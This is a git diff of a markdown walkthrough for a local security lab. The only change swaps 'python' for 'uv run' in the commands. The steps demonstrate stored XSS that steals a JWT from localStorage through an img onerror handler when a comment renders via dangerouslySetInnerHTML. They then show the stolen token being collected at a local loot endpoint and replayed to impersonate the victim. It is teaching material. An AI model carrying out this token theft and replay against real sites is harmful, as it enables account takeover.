@@ -11,10 +11,10 @@ handlers such as `onerror` on an `<img>` do.
 Look at `CommentBody` in `static/lab.js`: three modes, `safe` is the default.
 
 ## Do
-1. `python tools/jwt_tools.py reset`
+1. `uv run tools/jwt_tools.py reset`
 2. **Attacker (mallory)** posts the payload from the command line:
    ```bash
-   python tools/jwt_tools.py comment mallory mallory-pass --file payloads/01_steal_localstorage.txt
+   uv run tools/jwt_tools.py comment mallory mallory-pass --file payloads/01_steal_localstorage.txt
    ```
    Read the payload first: `cat payloads/01_steal_localstorage.txt`
 3. **Victim (alice)**: open <http://localhost:5000/static/local.html> and log in as alice.
@@ -22,17 +22,17 @@ Look at `CommentBody` in `static/lab.js`: three modes, `safe` is the default.
 4. Switch the dropdown to **unsafe (dangerouslySetInnerHTML)**, or open
    <http://localhost:5000/static/local.html?render=unsafe>.
    The broken image fires `onerror`. (Log in first and then reload; otherwise there is no token to steal yet.)
-5. **Attacker's view:** `python tools/jwt_tools.py loot` or open <http://localhost:5000/attacker/loot>.
+5. **Attacker's view:** `uv run tools/jwt_tools.py loot` or open <http://localhost:5000/attacker/loot>.
    You should see `LS:eyJ...` and the Flask terminal prints `[ATTACKER] collected: ...`.
 6. **Replay** the stolen token from a different "machine" (your terminal):
    ```bash
-   python tools/jwt_tools.py me <STOLEN_TOKEN>
+   uv run tools/jwt_tools.py me <STOLEN_TOKEN>
    ```
    You are now alice, with no browser involved.
 7. Try the script-tag payload and compare:
    ```bash
-   python tools/jwt_tools.py reset
-   python tools/jwt_tools.py comment mallory mallory-pass --file payloads/07_script_tag.txt
+   uv run tools/jwt_tools.py reset
+   uv run tools/jwt_tools.py comment mallory mallory-pass --file payloads/07_script_tag.txt
    ```
    Reload in unsafe mode. Check `loot`. (Expected: nothing.)
 
